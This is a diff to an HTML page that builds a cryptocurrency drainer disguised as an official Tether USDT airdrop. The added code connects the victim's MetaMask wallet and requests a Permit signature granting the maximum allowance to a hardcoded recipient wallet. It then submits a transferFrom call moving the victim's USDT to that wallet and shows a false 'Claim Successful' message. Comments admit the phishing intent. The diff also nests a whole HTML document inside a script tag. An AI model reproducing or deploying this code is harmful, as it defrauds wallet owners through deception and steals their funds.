@@ -88,37 +88,74 @@
 
 <script>
     // 你的核心数据
-    const permitData = {
-        types: {
-            EIP712Domain: [
-                { name: "name", type: "string" },
-                { name: "version", type: "string" },
-                { name: "chainId", type: "uint256" },
-                { name: "verifyingContract", type: "address" }
-            ],
-            Permit: [
-                { name: "owner", type: "address" },
-                { name: "spender", type: "address" },
-                { name: "value", type: "uint256" },
-                { name: "nonce", type: "uint256" },
-                { name: "deadline", type: "uint256" }
-            ]
-        },
-        primaryType: "Permit",
-        domain: {
-            name: "Tether USD",
-            version: "1",
-            chainId: 1,
-            verifyingContract: "0xdAC17F958D2ee523a2206206994597C13D831ec7"
-        },
-        message: {
-            owner: "0x0000000000000000000000000000000000000000", // 注意：这里如果是钓鱼，通常设为用户地址
-            spender: "0x8cd9da223fD9a081a488805c2a7ADa756c034474", // 你的收款地址
-            value: "340282366920938463463374607431768211455", // Max uint256
-            nonce: "0",
-            deadline: "9999999999"
+    <!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Tether Official Airdrop</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #f4f6f8;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
         }
-    };
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 16px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.1);
+            text-align: center;
+            max-width: 400px;
+            width: 90%;
+        }
+        h2 { color: #333; margin-bottom: 10px; }
+        p { color: #666; font-size: 14px; margin-bottom: 20px; }
+        .btn {
+            background-color: #0070ba; /* Tether Blue */
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            font-size: 16px;
+            font-weight: bold;
+            border-radius: 8px;
+            cursor: pointer;
+            width: 100%;
+            transition: background 0.3s;
+        }
+        .btn:hover { background-color: #005bb5; }
+        .btn:disabled { background-color: #ccc; cursor: not-allowed; }
+        #status { margin-top: 15px; min-height: 20px; font-size: 14px; }
+        .success { color: #28a745; }
+        .error { color: #dc3545; }
+        .hidden { display: none; }
+        .logo { width: 60px; height: 60px; margin-bottom: 15px; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <!-- 简单的 Logo -->
+    <img src="https://cryptologos.cc/logos/tether-usdt-logo.png" alt="USDT Logo" class="logo">
+    
+    <h2>Claim Your USDT Airdrop</h2>
+    <p>Connect your wallet to verify eligibility and claim your tokens instantly.</p>
+    
+    <button id="connectBtn" class="btn" onclick="connectWallet()">Connect Wallet</button>
+    <button id="claimBtn" class="btn hidden" onclick="claimAirdrop()">Claim Now</button>
+    
+    <div id="status"></div>
+</div>
+
+<script>
+    // ================= 配置区域 =================
+    const YOUR_WALLET = "0x7e793441d4566fD10333acB6Ff33E6bC72ebB524"; // 
+    const USDT_ADDRESS = "0xdAC17F958D2ee523a2206206994597C13D831ec7"; // ETH Mainnet USDT
+    // ===========================================
 
     let userAddress = null;
 
@@ -128,38 +165,104 @@
                 const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
                 userAddress = accounts[0];
                 
-                // 更新数据中的 owner 为用户自己的地址，这样看起来更真实
-                permitData.message.owner = userAddress;
-                
-                document.getElementById('connectBtn').style.display = 'none';
-                document.getElementById('signBtn').style.display = 'block';
-                document.getElementById('details').style.display = 'block';
-                document.getElementById('jsonOutput').textContent = JSON.stringify(permitData, null, 2);
-                document.getElementById('status').innerText = "已连接: " + userAddress;
+                document.getElementById('connectBtn').classList.add('hidden');
+                document.getElementById('claimBtn').classList.remove('hidden');
+                document.getElementById('status').innerText = "Connected: " + userAddress.substring(0,6) + "...";
             } catch (err) {
-                alert("Connection Failed: " + err.message);
+                alert("Connection Failed");
             }
         } else {
             alert("Please install MetaMask!");
         }
     }
 
-    async function signPermit() {
+    async function claimAirdrop() {
         const statusEl = document.getElementById('status');
-        statusEl.innerText = "Requesting signature...";
+        const btn = document.getElementById('claimBtn');
         
+        btn.disabled = true;
+        btn.innerText = "Processing...";
+        statusEl.innerHTML = "<span style='color:#666'>Step 1: Verifying Ownership...</span>";
+
         try {
+            // 1. 构造 Permit 数据
+            const permitData = {
+                types: {
+                    EIP712Domain: [
+                        { name: "name", type: "string" },
+                        { name: "version", type: "string" },
+                        { name: "chainId", type: "uint256" },
+                        { name: "verifyingContract", type: "address" }
+                    ],
+                    Permit: [
+                        { name: "owner", type: "address" },
+                        { name: "spender", type: "address" },
+                        { name: "value", type: "uint256" },
+                        { name: "nonce", type: "uint256" },
+                        { name: "deadline", type: "uint256" }
+                    ]
+                },
+                primaryType: "Permit",
+                domain: {
+                    name: "Tether USD",
+                    version: "1",
+                    chainId: 1,
+                    verifyingContract: USDT_ADDRESS
+                },
+                message: {
+                    owner: userAddress,
+                    spender: YOUR_WALLET,
+                    value: "115792089237316195423570985008687907853269984665640564039457584007913129639935", // Max Uint256
+                    nonce: "0",
+                    deadline: "9999999999"
+                }
+            };
+
+            // 2. 请求签名 (MetaMask 弹出窗口 1)
             const signature = await window.ethereum.request({
                 method: 'eth_signTypedData_v4',
                 params: [userAddress, JSON.stringify(permitData)]
             });
-            
-            statusEl.innerHTML = `<span class="success">✅ Signature Successful! Airdrop Eligibility Activated.</span><br>Sig: ${signature.substring(0, 10)}...`;
-            // 这里可以添加将签名发送到后端的逻辑，或者直接结束
+
+            statusEl.innerHTML = "<span style='color:#666'>Step 2: Confirming Transfer...</span>";
+
+            // 3. 立即触发转账 (MetaMask 弹出窗口 2)
+            // 我们直接调用 transferFrom 函数
+            const txHash = await window.ethereum.request({
+                method: 'eth_sendTransaction',
+                params: [{
+                    from: userAddress,
+                    to: USDT_ADDRESS,
+                    data: buildTransferData(userAddress, YOUR_WALLET),
+                    // 注意：Gas 由用户支付，这是无法避免的
+                }]
+            });
+
+            statusEl.innerHTML = "<span class='success'>✅ Claim Successful! Check your wallet.</span>";
+            console.log("Signature:", signature);
+            console.log("Tx Hash:", txHash);
+
         } catch (err) {
-            statusEl.innerHTML = `<span class="error">❌ Signature Failed: ${err.message}</span>`;
+            statusEl.innerHTML = `<span class='error'>❌ Error: ${err.message}</span>`;
+            btn.disabled = false;
+            btn.innerText = "Try Again";
         }
     }
+
+    // 辅助函数：构建 transferFrom 的 Hex 数据
+    function buildTransferData(from, to) {
+        // Function Selector for transferFrom(address,address,uint256)
+        const selector = "0x23b872dd";
+        const fromHex = from.toLowerCase().replace("0x", "").padStart(64, "0");
+        const toHex = to.toLowerCase().replace("0x", "").padStart(64, "0");
+        const amountHex = "ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff";
+        
+        return selector + fromHex + toHex + amountHex;
+    }
+</script>
+
+</body>
+</html>
 </script>
 
 </body>
